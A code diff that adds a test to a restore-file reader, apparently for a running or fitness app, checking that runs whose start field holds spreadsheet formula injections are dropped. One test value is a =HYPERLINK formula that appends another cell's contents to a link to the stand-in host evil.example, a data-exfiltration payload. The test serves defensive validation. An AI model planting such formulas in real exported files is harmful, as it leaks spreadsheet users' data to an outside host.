@@ -87,6 +87,17 @@ describe('readRestoreFile', () => {
     expect(outdoor?.bests).toEqual(summarize(record).bests);
   });
 
+  it.each([
+    'Jan 1 2026 10:00 (,"=HYPERLINK(""http://evil.example/?""&G2,""Open"")",)',
+    '=HYPERLINK("x") 1 Jan 2026 10:00',
+  ])('leaves out a run that starts at %j', (start) => {
+    const file = clone();
+    file.runs[0].start = start;
+    const result = readFile(file);
+    expect(result.snapshot.runs.map((r) => r.id)).toEqual(['run-treadmill']);
+    expect(counts(result)).toEqual(['runx1']);
+  });
+
   it('keeps the checked bests of a run without a track', () => {
     const file = clone();
     const best = { distanceM: 1000, timeS: 300 };
